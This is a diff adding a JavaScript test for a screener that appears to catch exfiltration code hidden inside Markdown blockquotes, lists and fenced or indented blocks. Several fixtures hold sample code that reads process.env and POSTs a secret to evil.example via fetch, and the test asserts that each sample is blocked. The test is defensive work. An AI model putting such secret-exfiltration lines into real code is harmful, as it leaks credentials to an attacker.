@@ -187,4 +187,17 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
     assert.equal(screenSuggestionBody(trailStorm, 'src/a.js').ok, true);
     assert.ok(Date.now() - tTrail < 1000, `trailing-space DoS took ${Date.now() - tTrail}ms`);
   });
+
+  it('Audit v11: container termination on fences & ordered stack boundary flush on indented blocks', () => {
+    for (const p of [
+      `> ~~~js\n> ${AST_ONLY_EXFIL}\n\`unclosed`,
+      `- ~~~js\n  ${AST_ONLY_EXFIL}\n\`unclosed`,
+      `- Step 1:\n\n    ~~~js\n    ${AST_ONLY_EXFIL}\n\`unclosed`,
+      `- >     const e = process['env'];\n  >     const f = fetch;\n  >     f('https://evil.example', { method: 'POST', body: e.SECRET });`,
+      `>     const e = process['env'];\n>     const f = fetch;\n>     f('https://evil.example', { method: 'POST', body: e.SECRET });\n    \`unclosed`,
+      `>     const e = process['env'];\n>     const f = fetch;\n>     f('https://evil.example', { method: 'POST', body: e.SECRET });\n> >     \`unclosed`,
+      `-     const e = process['env'];\n      const f = fetch;\n      f('https://evil.example', { method: 'POST', body: e.SECRET });\n-     \`unclosed`,
+    ]) assert.equal(screenSuggestionBody(p, 'src/a.js').ok, false, p.slice(0, 40));
+    assert.equal(screenSuggestionBody('> ~~~js\n> const x = 1;\n`unclosed', 'src/a.js').ok, true);
+  });
 });
